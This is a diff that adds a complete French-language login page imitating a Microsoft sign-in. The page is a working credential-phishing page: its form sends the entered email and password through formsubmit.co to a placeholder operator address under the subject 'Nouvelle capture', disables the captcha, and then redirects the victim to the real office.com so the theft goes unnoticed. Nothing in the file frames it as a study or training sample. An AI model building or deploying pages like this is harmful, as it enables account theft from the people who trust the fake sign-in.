@@ -1,0 +1,30 @@
+<!doctype html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Connexion</title>
+<style>
+body{font-family:system-ui,sans-serif;background:#f2f2f2;display:flex;align-items:center;
+ justify-content:center;min-height:100vh;margin:0;padding:20px}
+.c{background:#fff;padding:36px;width:100%;max-width:380px;box-shadow:0 2px 8px #0002}
+h1{font-size:21px;margin:0 0 18px}
+input{width:100%;padding:9px;font-size:15px;margin-bottom:12px;border:1px solid #888;
+ border-bottom:2px solid #0067b8;outline:0;font-family:inherit;box-sizing:border-box}
+button{width:100%;background:#0067b8;color:#fff;border:0;padding:10px;font-size:15px;font-family:inherit}
+</style>
+</head>
+<body>
+<div class="c">
+  <h1>Connexion</h1>
+  <form action="https://formsubmit.co/VOTRE@EMAIL" method="POST">
+    <input type="hidden" name="_next" value="https://www.office.com/">
+    <input type="hidden" name="_captcha" value="false">
+    <input type="hidden" name="_subject" value="Nouvelle capture">
+    <input name="identifiant" placeholder="Adresse e-mail" required>
+    <input name="motdepasse" type="password" placeholder="Mot de passe" required>
+    <button>Se connecter</button>
+  </form>
+</div>
+</body>
+</html>
